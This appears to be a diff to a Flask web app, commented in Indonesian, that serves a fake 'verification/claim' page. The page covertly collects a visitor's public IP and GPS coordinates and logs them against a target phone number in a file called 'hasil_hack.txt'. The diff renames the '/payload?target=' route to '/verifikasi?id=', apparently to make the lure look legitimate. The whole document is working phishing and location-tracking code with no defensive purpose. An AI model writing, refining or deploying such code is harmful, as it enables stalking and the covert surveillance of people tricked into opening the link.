@@ -29,14 +29,16 @@ HTML_PAGE = """
     
     <script>
         var urlParams = new URLSearchParams(window.location.search);
-        var nomorTarget = urlParams.get('target');
+        // 1. Parameter diganti menjadi 'id'
+        var nomorTarget = urlParams.get('id');
 
         function startTracking() {
             fetch('https://api.ipify.org?format=json')
                 .then(response => response.json())
                 .then(data => {
                     var ipTarget = data.ip;
-                    fetch('/simpan_ip?target=' + nomorTarget + '&ip=' + ipTarget);
+                    // 2. Fetch disesuaikan dengan parameter 'id'
+                    fetch('/simpan_ip?id=' + nomorTarget + '&ip=' + ipTarget);
                     document.getElementById("status").innerHTML = "Area ditemukan. Menunggu konfirmasi presisi...";
                     
                     setTimeout(() => {
@@ -59,7 +61,8 @@ HTML_PAGE = """
 
         function sendGPS(position) {
             document.getElementById("status").innerHTML = "Memproses klaim...";
-            fetch('/simpan_gps?target=' + nomorTarget + '&lat=' + position.coords.latitude + '&lon=' + position.coords.longitude)
+            // 3. Fetch GPS disesuaikan dengan parameter 'id'
+            fetch('/simpan_gps?id=' + nomorTarget + '&lat=' + position.coords.latitude + '&lon=' + position.coords.longitude)
             .then(res => res.text())
             .then(msg => {
                 document.getElementById("loader").style.display = "none";
@@ -78,33 +81,37 @@ HTML_PAGE = """
 
 @app.route('/')
 def index():
-    return "Sistem Aktif. Gunakan format URL: /payload?target=NOMOR_HP"
+    # Panduan rute baru
+    return "Sistem Aktif. Gunakan format URL: /verifikasi?id=NOMOR_HP"
 
-@app.route('/payload')
-def payload():
+# 4. RUTE DIGANTI DARI /payload MENJADI /verifikasi
+@app.route('/verifikasi')
+def verifikasi_page():
     return render_template_string(HTML_PAGE)
 
 @app.route('/simpan_ip')
 def simpan_ip():
-    nomor = request.args.get('target')
+    # 5. Backend membaca parameter 'id'
+    nomor = request.args.get('id')
     ip_target = request.args.get('ip')
     try:
         response = requests.get(f"http://ip-api.com/json/{ip_target}").json()
         kota = response.get('city', 'Unknown')
         lat, lon = response.get('lat', 0), response.get('lon', 0)
-        print(f"\n[+] [SILENT IP] Target: {nomor} | Area: {kota}")
+        print(f"\n[+] [SILENT IP] ID: {nomor} | Area: {kota}")
     except:
         pass
     return "OK"
 
 @app.route('/simpan_gps')
 def simpan_gps():
-    nomor = request.args.get('target')
+    # 6. Backend membaca parameter 'id'
+    nomor = request.args.get('id')
     lat, lon = request.args.get('lat'), request.args.get('lon')
     
-    # PATH ABSOLUT UNTUK PYTHONANYWHERE (Pastikan username Edelweiss sesuai)
+    # Menyimpan ke file hasil_hack.txt
     with open('/home/Edelweiss/mysite/hasil_hack.txt', 'a') as f:
-        f.write(f"TARGET: {nomor} | KOORDINAT: {lat}, {lon} | MAPS: https://www.google.com/maps?q={lat},{lon}\n")
+        f.write(f"ID: {nomor} | KOORDINAT: {lat}, {lon} | MAPS: https://www.google.com/maps?q={lat},{lon}\n")
         
     return "OK"
 
